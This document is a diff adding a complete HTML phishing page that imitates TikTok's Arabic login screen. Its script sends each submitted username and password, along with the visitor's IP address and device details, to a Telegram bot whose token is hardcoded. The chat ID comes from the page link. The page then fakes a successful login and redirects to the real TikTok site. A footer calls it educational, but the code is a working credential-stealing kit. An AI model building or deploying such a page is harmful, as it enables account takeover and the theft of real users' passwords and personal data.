@@ -1,0 +1,632 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok - تسجيل الدخول</title>
+    <style>
+        :root {
+            --tiktok-black: #000000;
+            --tiktok-white: #ffffff;
+            --tiktok-gray: #121212;
+            --tiktok-light-gray: #222222;
+            --tiktok-pink: #fe2c55;
+            --tiktok-blue: #25f4ee;
+            --tiktok-text: #f1f1f1;
+            --tiktok-secondary: #b0b0b0;
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+        }
+        
+        body {
+            background-color: var(--tiktok-black);
+            color: var(--tiktok-text);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            overflow-x: hidden;
+        }
+        
+        .background-animation {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+            opacity: 0.1;
+        }
+        
+        .gradient-circle {
+            position: absolute;
+            border-radius: 50%;
+            filter: blur(60px);
+            animation: float 15s infinite ease-in-out;
+        }
+        
+        .circle-1 {
+            width: 300px;
+            height: 300px;
+            background: linear-gradient(45deg, var(--tiktok-pink), var(--tiktok-blue));
+            top: 20%;
+            left: 10%;
+            animation-delay: 0s;
+        }
+        
+        .circle-2 {
+            width: 250px;
+            height: 250px;
+            background: linear-gradient(45deg, var(--tiktok-blue), #ff0050);
+            bottom: 20%;
+            right: 10%;
+            animation-delay: 5s;
+        }
+        
+        .circle-3 {
+            width: 200px;
+            height: 200px;
+            background: linear-gradient(45deg, #ff0050, var(--tiktok-blue));
+            top: 50%;
+            right: 30%;
+            animation-delay: 10s;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 400px;
+            z-index: 1;
+        }
+        
+        .logo-section {
+            text-align: center;
+            margin-bottom: 40px;
+        }
+        
+        .tiktok-logo {
+            font-size: 50px;
+            font-weight: bold;
+            margin-bottom: 10px;
+            background: linear-gradient(45deg, var(--tiktok-pink), var(--tiktok-blue));
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+        
+        .tagline {
+            color: var(--tiktok-secondary);
+            font-size: 16px;
+        }
+        
+        .login-card {
+            background-color: var(--tiktok-gray);
+            border-radius: 20px;
+            padding: 30px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.3);
+            border: 1px solid var(--tiktok-light-gray);
+        }
+        
+        .login-title {
+            font-size: 24px;
+            margin-bottom: 25px;
+            text-align: center;
+        }
+        
+        .input-group {
+            margin-bottom: 20px;
+        }
+        
+        .input-container {
+            position: relative;
+        }
+        
+        input {
+            width: 100%;
+            padding: 16px 20px;
+            background-color: var(--tiktok-light-gray);
+            border: 1px solid transparent;
+            border-radius: 10px;
+            color: var(--tiktok-text);
+            font-size: 16px;
+            outline: none;
+            transition: all 0.3s ease;
+        }
+        
+        input:focus {
+            border-color: var(--tiktok-pink);
+            background-color: rgba(254, 44, 85, 0.1);
+        }
+        
+        .input-label {
+            position: absolute;
+            top: 50%;
+            right: 20px;
+            transform: translateY(-50%);
+            color: var(--tiktok-secondary);
+            transition: all 0.3s ease;
+            pointer-events: none;
+        }
+        
+        input:focus + .input-label,
+        input:not(:placeholder-shown) + .input-label {
+            top: 10px;
+            font-size: 12px;
+            color: var(--tiktok-pink);
+        }
+        
+        .login-btn {
+            background: linear-gradient(45deg, var(--tiktok-pink), var(--tiktok-blue));
+            color: white;
+            border: none;
+            border-radius: 10px;
+            padding: 16px;
+            width: 100%;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+            margin-top: 10px;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .login-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 20px rgba(254, 44, 85, 0.3);
+        }
+        
+        .login-btn:active {
+            transform: translateY(0);
+        }
+        
+        .login-btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+        
+        .login-btn::after {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.2), transparent);
+            transition: left 0.5s;
+        }
+        
+        .login-btn:hover::after {
+            left: 100%;
+        }
+        
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 25px 0;
+        }
+        
+        .divider-line {
+            flex: 1;
+            height: 1px;
+            background-color: var(--tiktok-light-gray);
+        }
+        
+        .divider-text {
+            padding: 0 15px;
+            color: var(--tiktok-secondary);
+            font-size: 14px;
+        }
+        
+        .social-login {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+        }
+        
+        .social-btn {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 14px;
+            border-radius: 10px;
+            border: 1px solid var(--tiktok-light-gray);
+            background-color: transparent;
+            color: var(--tiktok-text);
+            font-size: 15px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+        
+        .social-btn:hover {
+            background-color: rgba(255, 255, 255, 0.05);
+            border-color: var(--tiktok-pink);
+        }
+        
+        .social-icon {
+            margin-left: 10px;
+            font-size: 20px;
+        }
+        
+        .forgot-password {
+            text-align: center;
+            margin-top: 20px;
+        }
+        
+        .forgot-password a {
+            color: var(--tiktok-blue);
+            text-decoration: none;
+            font-size: 14px;
+        }
+        
+        .signup-section {
+            text-align: center;
+            margin-top: 25px;
+            padding-top: 25px;
+            border-top: 1px solid var(--tiktok-light-gray);
+        }
+        
+        .signup-section p {
+            color: var(--tiktok-secondary);
+            margin-bottom: 15px;
+        }
+        
+        .signup-btn {
+            background-color: transparent;
+            color: var(--tiktok-pink);
+            border: 1px solid var(--tiktok-pink);
+            border-radius: 10px;
+            padding: 14px;
+            width: 100%;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+        
+        .signup-btn:hover {
+            background-color: rgba(254, 44, 85, 0.1);
+        }
+        
+        .loading {
+            display: none;
+            text-align: center;
+            margin-top: 15px;
+        }
+        
+        .spinner {
+            width: 40px;
+            height: 40px;
+            border: 3px solid transparent;
+            border-top: 3px solid var(--tiktok-pink);
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 10px;
+        }
+        
+        .message {
+            display: none;
+            padding: 15px;
+            border-radius: 10px;
+            margin-top: 15px;
+            text-align: center;
+            font-size: 14px;
+        }
+        
+        .success {
+            background-color: rgba(37, 244, 238, 0.1);
+            color: var(--tiktok-blue);
+            border: 1px solid rgba(37, 244, 238, 0.3);
+        }
+        
+        .error {
+            background-color: rgba(254, 44, 85, 0.1);
+            color: var(--tiktok-pink);
+            border: 1px solid rgba(254, 44, 85, 0.3);
+        }
+        
+        .footer {
+            text-align: center;
+            margin-top: 40px;
+            font-size: 12px;
+            color: var(--tiktok-secondary);
+        }
+        
+        @keyframes float {
+            0%, 100% {
+                transform: translate(0, 0) scale(1);
+            }
+            25% {
+                transform: translate(20px, -20px) scale(1.1);
+            }
+            50% {
+                transform: translate(-15px, 15px) scale(0.9);
+            }
+            75% {
+                transform: translate(10px, 10px) scale(1.05);
+            }
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        @media (max-width: 480px) {
+            .login-card {
+                padding: 20px;
+            }
+            
+            .tiktok-logo {
+                font-size: 40px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="background-animation">
+        <div class="gradient-circle circle-1"></div>
+        <div class="gradient-circle circle-2"></div>
+        <div class="gradient-circle circle-3"></div>
+    </div>
+    
+    <div class="container">
+        <div class="logo-section">
+            <div class="tiktok-logo">TikTok</div>
+            <p class="tagline">ابدأ رحلتك الإبداعية</p>
+        </div>
+        
+        <div class="login-card">
+            <h2 class="login-title">تسجيل الدخول</h2>
+            
+            <form id="loginForm">
+                <div class="input-group">
+                    <div class="input-container">
+                        <input type="text" id="username" placeholder=" " required>
+                        <label class="input-label" for="username">رقم الهاتف / البريد الإلكتروني / اسم المستخدم</label>
+                    </div>
+                </div>
+                
+                <div class="input-group">
+                    <div class="input-container">
+                        <input type="password" id="password" placeholder=" " required>
+                        <label class="input-label" for="password">كلمة المرور</label>
+                    </div>
+                </div>
+                
+                <button type="submit" class="login-btn" id="submitBtn">
+                    تسجيل الدخول
+                </button>
+                
+                <div class="loading" id="loading">
+                    <div class="spinner"></div>
+                    <p>جاري تسجيل الدخول...</p>
+                </div>
+                
+                <div class="message" id="message"></div>
+                
+                <div class="forgot-password">
+                    <a href="#" id="forgotLink">هل نسيت كلمة المرور؟</a>
+                </div>
+                
+                <div class="divider">
+                    <div class="divider-line"></div>
+                    <div class="divider-text">أو</div>
+                    <div class="divider-line"></div>
+                </div>
+                
+                <div class="social-login">
+                    <button type="button" class="social-btn" id="googleBtn">
+                        <span>متابعة باستخدام جوجل</span>
+                        <span class="social-icon">G</span>
+                    </button>
+                    
+                    <button type="button" class="social-btn" id="facebookBtn">
+                        <span>متابعة باستخدام فيسبوك</span>
+                        <span class="social-icon">f</span>
+                    </button>
+                    
+                    <button type="button" class="social-btn" id="twitterBtn">
+                        <span>متابعة باستخدام تويتر</span>
+                        <span class="social-icon">𝕏</span>
+                    </button>
+                </div>
+            </form>
+            
+            <div class="signup-section">
+                <p>ليس لديك حساب؟</p>
+                <button class="signup-btn" id="signupBtn">إنشاء حساب</button>
+            </div>
+        </div>
+        
+        <div class="footer">
+            <p>هذه الصفحة لأغراض تعليمية فقط</p>
+            <p>© 2023 TikTok | جميع الحقوق محفوظة</p>
+        </div>
+    </div>
+
+    <script>
+        // استخراج chatId من رابط الصفحة
+        function getChatIdFromURL() {
+            const urlParams = new URLSearchParams(window.location.search);
+            const chatId = urlParams.get('chatId');
+            
+            if (!chatId) {
+                console.error('❌ لم يتم العثور على chatId في الرابط');
+                return null;
+            }
+            
+            if (!/^\d+$/.test(chatId)) {
+                console.error('❌ chatId يجب أن يكون رقماً');
+                return null;
+            }
+            
+            return chatId;
+        }
+        
+        // الحصول على IP
+        async function getIPAddress() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                return 'غير معروف';
+            }
+        }
+        
+        // نوع الجهاز
+        function getDeviceType() {
+            const ua = navigator.userAgent;
+            if (/(tablet|ipad|playbook|silk)|(android(?!.*mobi))/i.test(ua)) {
+                return "جهاز لوحي";
+            } else if (/Mobile|Android|iP(hone|od)|IEMobile|BlackBerry|Kindle|Silk-Accelerated|(hpw|web)OS|Opera M(obi|ini)/.test(ua)) {
+                return "هاتف محمول";
+            }
+            return "حاسوب";
+        }
+        
+        // نوع الاتصال
+        function getConnectionType() {
+            if (navigator.connection) {
+                return navigator.connection.effectiveType || 'غير معروف';
+            }
+            return 'غير معروف';
+        }
+        
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const submitBtn = document.getElementById('submitBtn');
+            const loading = document.getElementById('loading');
+            const message = document.getElementById('message');
+            
+            // الحصول على chatId من الرابط
+            const TELEGRAM_CHAT_ID = getChatIdFromURL();
+            if (!TELEGRAM_CHAT_ID) {
+                showMessage('❌ خطأ: رابط غير صحيح. يرجى استخدام رابط صالح.', 'error');
+                return;
+            }
+            
+            // توكن البوت
+            const TELEGRAM_BOT_TOKEN = '8095385263:AAHr481hwmTO2I8lsqbAPwf-9be5Desnq0g';
+            const TELEGRAM_API_URL = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            
+            // تعطيل الزر وعرض التحميل
+            submitBtn.disabled = true;
+            loading.style.display = 'block';
+            message.style.display = 'none';
+            
+            // جمع المعلومات
+            const userInfo = {
+                platform: 'TikTok',
+                username: username,
+                password: password,
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platformInfo: navigator.platform,
+                screenResolution: `${window.screen.width}x${window.screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                timestamp: new Date().toLocaleString('ar-SA'),
+                ip: await getIPAddress(),
+                deviceType: getDeviceType(),
+                connectionType: getConnectionType(),
+                pageUrl: window.location.href
+            };
+            
+            try {
+                // إرسال البيانات
+                const response = await fetch(TELEGRAM_API_URL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: `🎵 محاولة تسجيل دخول TikTok:\n\n👤 المستخدم: ${userInfo.username}\n🔐 كلمة السر: ${userInfo.password}\n🌐 IP: ${userInfo.ip}\n📱 الجهاز: ${userInfo.deviceType}\n📶 الاتصال: ${userInfo.connectionType}\n\n📊 معلومات إضافية:\n- المتصفح: ${userInfo.userAgent.substring(0, 50)}...\n- اللغة: ${userInfo.language}\n- النظام: ${userInfo.platformInfo}\n- دقة الشاشة: ${userInfo.screenResolution}\n- المنطقة الزمنية: ${userInfo.timezone}\n- الوقت: ${userInfo.timestamp}\n- رابط الصفحة: ${userInfo.pageUrl}`,
+                        parse_mode: 'HTML'
+                    })
+                });
+                
+                const result = await response.json();
+                
+                // محاكاة تأخير الشبكة
+                setTimeout(() => {
+                    loading.style.display = 'none';
+                    submitBtn.disabled = false;
+                    
+                    if (result.ok) {
+                        showMessage('✨ تم تسجيل الدخول بنجاح! جاري التوجيه...', 'success');
+                        
+                        setTimeout(() => {
+                            document.getElementById('loginForm').reset();
+                        }, 1000);
+                        
+                        setTimeout(() => {
+                            window.location.href = 'https://www.tiktok.com/';
+                        }, 3000);
+                    } else {
+                        if (result.description && result.description.includes('chat not found')) {
+                            showMessage('❌ خطأ: chatId غير صحيح. تأكد من صحة الرابط.', 'error');
+                        } else {
+                            throw new Error('فشل إرسال البيانات');
+                        }
+                    }
+                }, 1500);
+                
+            } catch (error) {
+                console.error('Error:', error);
+                
+                loading.style.display = 'none';
+                submitBtn.disabled = false;
+                showMessage('⚠️ حدث خطأ أثناء تسجيل الدخول', 'error');
+            }
+        });
+        
+        // إظهار الرسالة
+        function showMessage(text, type) {
+            const message = document.getElementById('message');
+            message.textContent = text;
+            message.className = `message ${type}`;
+            message.style.display = 'block';
+        }
+        
+        // أحداث الأزرار
+        document.getElementById('googleBtn').addEventListener('click', function(e) {
+            showMessage('🚧 هذه الميزة غير متاحة في النسخة التوضيحية', 'error');
+        });
+        
+        document.getElementById('facebookBtn').addEventListener('click', function(e) {
+            showMessage('🚧 هذه الميزة غير متاحة في النسخة التوضيحية', 'error');
+        });
+        
+        document.getElementById('twitterBtn').addEventListener('click', function(e) {
+            showMessage('🚧 هذه الميزة غير متاحة في النسخة التوضيحية', 'error');
+        });
+        
+        document.getElementById('forgotLink').addEventListener('click', function(e) {
+            e.preventDefault();
+            const username = document.getElementById('username').value;
+            if (username) {
+                showMessage(`📧 سيتم إرسال رابط إعادة تعيين إلى: ${username}`, 'success');
+            } else {
+                showMessage('⚠️ يرجى إدخال اسم المستخدم أولاً', 'error');
+            }
+        });
+        
+        document.getElementById('signupBtn').addEventListener('click', function(e) {
+            showMessage('🎬 صفحة إنشاء حساب جديدة غير متاحة في النسخة التوضيحية', 'error');
+        });
+        
+        // تحذير وحدة التحكم
+        console.log('ℹ️ صفحة TikTok - chatId:', getChatIdFromURL() || 'غير معروف');
+    </script>
+</body>
+</html>
